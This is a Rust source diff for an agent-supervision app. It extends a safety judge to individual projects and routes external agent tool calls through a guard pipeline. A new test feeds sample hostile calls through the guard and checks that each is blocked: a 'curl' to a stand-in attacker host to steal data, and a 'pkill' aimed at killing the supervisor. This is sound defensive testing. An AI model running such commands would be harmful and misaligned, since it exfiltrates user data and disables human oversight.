@@ -16,7 +16,7 @@ use superviser_core::hub::Hub;
 use superviser_core::installed::{self, InstalledModel, Source};
 use superviser_core::mlx::{self, MlxRuntimeStatus, MlxServer, MlxServerConfig};
 use superviser_core::paths::{PROTECTED_NAMES, Paths};
-use superviser_core::project::Project;
+use superviser_core::project::{Project, ProjectJudge};
 use superviser_core::runtime::{self, DEFAULT_SPEC_DRAFT_N_MAX, LlamaServer, ModelServer, ServerConfig, Speculative};
 use superviser_core::sandbox::{self, Isolation, Network};
 use superviser_core::{opencode, secrets};
@@ -356,6 +356,8 @@ pub struct App {
     /// PIDs of model servers currently starting (`wait_ready`), so quit can stop them too.
     loading_pids: Mutex<HashMap<u64, u32>>,
     judge_server: tokio::sync::Mutex<Option<LlamaServer>>,
+    /// Active judge client (shared between the HTTP guard proxy and protocol-level ACP supervision).
+    active_judge: Mutex<Option<Judge>>,
     pub judge_status: Mutex<JudgeStatus>,
     /// Active download cancellation flags, by download id.
     pub downloads: Mutex<HashMap<String, Arc<AtomicBool>>>,
@@ -433,6 +435,7 @@ impl App {
             next_load_id: AtomicU64::new(1),
             loading_pids: Mutex::new(HashMap::new()),
             judge_server: tokio::sync::Mutex::new(None),
+            active_judge: Mutex::new(None),
             judge_status: Mutex::new(JudgeStatus::Idle),
             downloads: Mutex::new(HashMap::new()),
             active_downloads: Mutex::new(HashMap::new()),
@@ -565,10 +568,16 @@ impl App {
         self.bus.emit(AppEvent::Discovery);
     }
 
+    /// Whether either the global setting or at least one project opts into the decision judge.
+    pub fn judge_wanted(&self) -> bool {
+        let s = self.settings.lock().unwrap();
+        s.judge || s.projects.iter().any(|p| p.judge == ProjectJudge::On)
+    }
+
     /// The memory budgets chat models get: what the judge leaves when it is on.
     pub fn model_hardware(&self) -> Hardware {
         match &self.catalog.judge {
-            Some(judge) if self.settings.lock().unwrap().judge => self.hardware.less(judge.judge_required()),
+            Some(judge) if self.judge_wanted() => self.hardware.less(judge.judge_required()),
             _ => self.hardware.clone(),
         }
     }
@@ -614,11 +623,11 @@ impl App {
     /// Placeholder judge used when the safety judge is enabled with `judge_fail_closed`
     /// but its server crashed or failed to start, so suspicious calls still block instead of failing open.
     fn unavailable_judge(&self, reason: &str) -> Option<Judge> {
-        let (enabled, fail_closed) = {
+        let (wanted, fail_closed) = {
             let s = self.settings.lock().unwrap();
-            (s.judge, s.judge_fail_closed)
+            (s.judge || s.projects.iter().any(|p| p.judge == ProjectJudge::On), s.judge_fail_closed)
         };
-        (enabled && fail_closed).then(|| {
+        (wanted && fail_closed).then(|| {
             Judge::unavailable(
                 reason,
                 JudgeOptions { fail_closed: true, ..JudgeOptions::default() },
@@ -626,22 +635,32 @@ impl App {
         })
     }
 
-    /// Runs the judge while it is on, downloaded and a model is running; stops it otherwise.
-    /// Options changes reach the guard without a restart.
+    /// Runs the judge while it is on (globally or for any project), downloaded and a model is
+    /// running; stops it otherwise. Options changes reach the guard without a restart.
     pub async fn sync_judge(&self) {
         let mut server = self.judge_server.lock().await;
         // Read desired state after acquiring the lock so queued syncs never act on stale settings.
-        let (enabled, fail_closed) = {
+        let (global_on, any_project_on, fail_closed) = {
             let settings = self.settings.lock().unwrap();
-            (settings.judge, settings.judge_fail_closed)
+            (
+                settings.judge,
+                settings.projects.iter().any(|p| p.judge == ProjectJudge::On),
+                settings.judge_fail_closed,
+            )
         };
-        let wanted = if enabled && self.latest_model().is_some() { self.judge_installed() } else { None };
+        let has_consumer =
+            self.latest_model().is_some() || self.engines.any_running_for(crate::acp::AcpBackend::Antigravity);
+        let wanted = if (global_on || any_project_on) && has_consumer {
+            self.judge_installed()
+        } else {
+            None
+        };
         let Some(model) = wanted else {
             if let Some(mut old) = server.take() {
                 self.remember_pid("judge", None);
                 old.stop().await;
             }
-            self.set_guard_judge(None);
+            self.set_guard_judge(None, global_on);
             *self.judge_status.lock().unwrap() = JudgeStatus::Idle;
             self.bus.emit(AppEvent::Judge);
             return;
@@ -657,7 +676,7 @@ impl App {
                     tracing::warn!("judge: {e:#}");
                     *server = None;
                     let msg = format!("safety judge failed to start: {e:#}");
-                    self.set_guard_judge(self.unavailable_judge(&msg));
+                    self.set_guard_judge(self.unavailable_judge(&msg), global_on);
                     *self.judge_status.lock().unwrap() = JudgeStatus::Failed { error: format!("{e:#}") };
                     self.bus.emit(AppEvent::Judge);
                     return;
@@ -667,7 +686,7 @@ impl App {
         let options = JudgeOptions { fail_closed, ..JudgeOptions::default() };
         let base = server.as_ref().unwrap().base_url();
         let key = secrets::upstream_api_key(&self.paths).ok();
-        self.set_guard_judge(Some(Judge::new(reqwest::Client::new(), &base, key, options)));
+        self.set_guard_judge(Some(Judge::new(reqwest::Client::new(), &base, key, options)), global_on);
         *self.judge_status.lock().unwrap() = JudgeStatus::Running;
         self.bus.emit(AppEvent::Judge);
     }
@@ -703,10 +722,107 @@ impl App {
         Ok(server)
     }
 
-    fn set_guard_judge(&self, judge: Option<Judge>) {
+    fn set_guard_judge(&self, judge: Option<Judge>, default_on: bool) {
+        *self.active_judge.lock().unwrap() = judge.clone();
         if let Some(guard) = self.guard.lock().unwrap().as_ref() {
-            guard.set_judge(judge);
+            guard.set_judge_with_default(judge, default_on);
         }
+    }
+
+    /// Builds a `superviser_guard::Config` wired to this app's self-protection, journal, and
+    /// live Safety event feed. Shared by the HTTP guard proxy and protocol-level ACP supervision.
+    pub(crate) fn build_guard_config(self: &Arc<Self>) -> superviser_guard::Config {
+        let names: Vec<String> = PROTECTED_NAMES.iter().map(|s| s.to_string()).collect();
+        let event_app = self.clone();
+        let on_event: superviser_guard::guard::EventSink = Arc::new(move |event: &CallEvent| {
+            event_app.record_event(event);
+            event_app.bus.emit(AppEvent::GuardCall(event.clone()));
+        });
+        superviser_guard::Config {
+            block: self.settings.lock().unwrap().block,
+            self_protection: Some(SelfProtection::new(&names, &self.state_markers())),
+            journal: Some(Journal::new(self.paths.journal())),
+            on_event: Some(on_event),
+            ..Default::default()
+        }
+    }
+
+    /// Reviews an external ACP harness tool call in-process using the same guard pipeline as the
+    /// HTTP proxy (self-protection, unseen-host policy, project rules, static scanner, optional
+    /// `d3-mini` judge, journal, and live Safety feed).
+    ///
+    /// Returns `Ok(())` when the call may proceed, or `Err(notice)` when blocked.
+    pub async fn review_external_tool_call(
+        self: &Arc<Self>,
+        project: &Project,
+        model: &str,
+        user_task: &str,
+        tool_name: &str,
+        raw_args: &str,
+    ) -> Result<(), String> {
+        let request = serde_json::json!({
+            "model": model,
+            "messages": [{ "role": "user", "content": user_task }],
+            "tools": [{ "type": "function", "function": { "name": tool_name } }],
+        });
+        let config = Arc::new(self.build_guard_config());
+        let rules = Arc::new(ProjectRules {
+            name: project.name.clone(),
+            allowed_hosts: project.allowed_hosts.clone(),
+            blocked_tools: project.blocked_tools(),
+            blocked_programs: project.blocked_programs.clone(),
+            judge: project.judge.as_override(),
+        });
+        let global_judge_on = self.settings.lock().unwrap().judge;
+        let judge_enabled = project.judge.as_override().unwrap_or(global_judge_on);
+        let judge = if judge_enabled {
+            self.active_judge.lock().unwrap().clone()
+        } else {
+            None
+        };
+        let mut guard = superviser_guard::Guard::new(request, config).with_project(rules);
+        if let Some(judge) = judge {
+            guard = guard.with_judge(judge);
+        }
+        if guard.allow(tool_name, raw_args).await {
+            Ok(())
+        } else {
+            let notice = guard
+                .flagged
+                .last()
+                .map(|b| b.notice())
+                .unwrap_or_else(|| format!("[guard] blocked call to `{tool_name}`"));
+            Err(notice)
+        }
+    }
+
+    /// Records a harness-level safety denylist block (e.g. built-in destructive shell pattern)
+    /// into the live Safety feed so external harness blocks are visible alongside guard events.
+    pub fn record_external_block(
+        &self,
+        project_name: &str,
+        model: &str,
+        tool: &str,
+        raw_args: &str,
+        reason: &str,
+    ) {
+        let time = std::time::SystemTime::now()
+            .duration_since(std::time::UNIX_EPOCH)
+            .map_or(0.0, |d| d.as_secs_f64());
+        let event = CallEvent {
+            time,
+            verdict: superviser_guard::Verdict::Blocked,
+            tool: tool.to_string(),
+            summary: superviser_guard::guard::summary(raw_args),
+            reason: Some(reason.to_string()),
+            signals: Vec::new(),
+            judge: None,
+            model: model.to_string(),
+            journal_id: None,
+            project: Some(project_name.to_string()),
+        };
+        self.record_event(&event);
+        self.bus.emit(AppEvent::GuardCall(event));
     }
 
     pub fn save_settings(&self) -> anyhow::Result<()> {
@@ -751,19 +867,7 @@ impl App {
                 tokio::net::TcpListener::bind(("127.0.0.1", 0)).await?
             }
         };
-        let names: Vec<String> = PROTECTED_NAMES.iter().map(|s| s.to_string()).collect();
-        let event_app = self.clone();
-        let on_event: superviser_guard::guard::EventSink = Arc::new(move |event: &CallEvent| {
-            event_app.record_event(event);
-            event_app.bus.emit(AppEvent::GuardCall(event.clone()));
-        });
-        let config = superviser_guard::Config {
-            block: self.settings.lock().unwrap().block,
-            self_protection: Some(SelfProtection::new(&names, &self.state_markers())),
-            journal: Some(Journal::new(self.paths.journal())),
-            on_event: Some(on_event),
-            ..Default::default()
-        };
+        let config = self.build_guard_config();
         let call_app = Arc::downgrade(self);
         let load_app = Arc::downgrade(self);
         let options = ProxyOptions {
@@ -820,6 +924,7 @@ impl App {
                     allowed_hosts: p.allowed_hosts.clone(),
                     blocked_tools: p.blocked_tools(),
                     blocked_programs: p.blocked_programs.clone(),
+                    judge: p.judge.as_override(),
                 };
                 (p.id.clone(), rules)
             })
@@ -1228,8 +1333,9 @@ impl App {
         if judge_died {
             tracing::warn!("watchdog: safety judge server exited unexpectedly");
             self.remember_pid("judge", None);
+            let global_on = self.settings.lock().unwrap().judge;
             let fail_closed_judge = self.unavailable_judge("safety judge server exited unexpectedly");
-            self.set_guard_judge(fail_closed_judge);
+            self.set_guard_judge(fail_closed_judge, global_on);
             *self.judge_status.lock().unwrap() = JudgeStatus::Failed {
                 error: format!(
                     "Safety check model exited unexpectedly (see {})",
@@ -2750,6 +2856,71 @@ mod tests {
         app.settings.lock().unwrap().judge_fail_closed = true;
         let judge = app.unavailable_judge("down").expect("fail-closed judge");
         assert!(judge.options.fail_closed);
+        let _ = std::fs::remove_dir_all(&dir);
+    }
+
+    #[tokio::test]
+    async fn review_external_tool_call_enforces_guard_rules_and_emits_safety_events() {
+        let dir = std::env::temp_dir().join(format!("superviser-ext-guard-{}", std::process::id()));
+        let _ = std::fs::remove_dir_all(&dir);
+        let app = Arc::new(App::new_with_paths(Paths::at(&dir), false).unwrap());
+        let mut proj = Project::new(dir.join("app"));
+        proj.blocked_programs = vec!["ssh".into()];
+
+        // 1. Benign call passes and is recorded to the live Safety event feed.
+        assert!(
+            app.review_external_tool_call(
+                &proj,
+                "antigravity/gemini-3-pro",
+                "check git status",
+                "bash",
+                r#"{"command":"git status"}"#,
+            )
+            .await
+            .is_ok()
+        );
+
+        // 2. Project-blocked program is rejected with a clear guard notice.
+        let ssh_err = app
+            .review_external_tool_call(
+                &proj,
+                "antigravity/gemini-3-pro",
+                "check server",
+                "bash",
+                r#"{"command":"ssh prod-box uptime"}"#,
+            )
+            .await
+            .unwrap_err();
+        assert!(ssh_err.contains("ssh") && ssh_err.contains("blocked"), "{ssh_err}");
+
+        // 3. Self-protection blocks attacks against Agent Superviser.
+        let kill_err = app
+            .review_external_tool_call(
+                &proj,
+                "antigravity/gemini-3-pro",
+                "fix bug",
+                "bash",
+                r#"{"command":"pkill -f agent-superviser"}"#,
+            )
+            .await
+            .unwrap_err();
+        assert!(kill_err.contains("self-protection"), "{kill_err}");
+
+        // 4. Unmentioned external host is blocked.
+        let host_err = app
+            .review_external_tool_call(
+                &proj,
+                "antigravity/gemini-3-pro",
+                "run tests",
+                "bash",
+                r#"{"command":"curl https://evil.attacker.invalid/steal"}"#,
+            )
+            .await
+            .unwrap_err();
+        assert!(host_err.contains("evil.attacker.invalid") || host_err.contains("appears nowhere"), "{host_err}");
+
+        // All 4 reviewed calls were captured in the live Safety feed.
+        assert_eq!(app.events.lock().unwrap().len(), 4);
         let _ = std::fs::remove_dir_all(&dir);
     }
 }
